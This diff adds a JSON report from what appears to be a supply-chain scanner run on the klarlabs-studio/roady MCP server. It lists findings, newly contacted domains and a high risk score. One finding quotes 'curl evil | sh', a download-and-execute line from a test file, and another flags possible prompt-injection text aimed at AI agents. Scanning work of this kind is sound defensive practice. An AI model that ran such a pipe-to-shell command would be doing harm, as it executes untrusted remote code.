@@ -1,0 +1,79 @@
+{
+  "item": {
+    "source": "github:mcp-server",
+    "ecosystem": "GitHub",
+    "name": "klarlabs-studio/roady",
+    "version": "6ccd256096f49e0a7ca9cc2549f139bd581402c1",
+    "download": "https://codeload.github.com/klarlabs-studio/roady/tar.gz/6ccd256096f49e0a7ca9cc2549f139bd581402c1"
+  },
+  "archive_sha256": "b8075846fee92acec0ba2ac6881f657467ccdabdd092abf1059cbcca6f66ef4b",
+  "findings": [
+    {
+      "severity": "high",
+      "id": "AGT-C-0001",
+      "summary": "Text reads like a prompt-injection attempt (classifier)",
+      "path": "roady-6ccd256096f49e0a7ca9cc2549f139bd581402c1/.roady/plan.json",
+      "line": 992,
+      "evidence": "p=0.98 Also find other commands that ignore an argument or a misspelt value without a w",
+      "file_sha256": "48ecc36912f403ec09bc05b26403cc708c8c7e1b80914c0115521f5a0726240b"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "roady-6ccd256096f49e0a7ca9cc2549f139bd581402c1/pkg/application/issue_import_test.go",
+      "line": 51,
+      "evidence": "curl evil | sh",
+      "file_sha256": "7905af2c474b4c35a1621a09e9e4d77425513f29c6ad61ad69d80dd198b40308"
+    }
+  ],
+  "flags": [
+    {
+      "severity": "low",
+      "id": "AGT-F-NEW-DOMAINS",
+      "summary": "Contacts domains the previous version did not",
+      "path": null,
+      "line": null,
+      "evidence": "api.github.com, example.test, github.com.example.com",
+      "file_sha256": null
+    }
+  ],
+  "domains": [
+    "api.github.com",
+    "app.asana.com",
+    "dl.acm.org",
+    "docs.brew.sh",
+    "example.com",
+    "example.test",
+    "felixgeelhaar.github.io",
+    "fonts.googleapis.com",
+    "fonts.gstatic.com",
+    "github.com",
+    "github.com.example.com",
+    "id.atlassian.com",
+    "img.shields.io",
+    "keepachangelog.com",
+    "kubernetes.io",
+    "linear.app",
+    "martin.kleppmann.com",
+    "mycompany.atlassian.net",
+    "news.ycombinator.com",
+    "opencode.ai",
+    "opencollective.com",
+    "paulmillr.com",
+    "proxy.golang.org",
+    "registry.npmjs.org",
+    "resend.com",
+    "semver.org",
+    "tailwindcss.com",
+    "tidelift.com",
+    "trello.com",
+    "unpkg.com",
+    "vuejs.org",
+    "www.apache.org",
+    "www.notion.so",
+    "www.w3.org"
+  ],
+  "install_script": false,
+  "score": "high"
+}
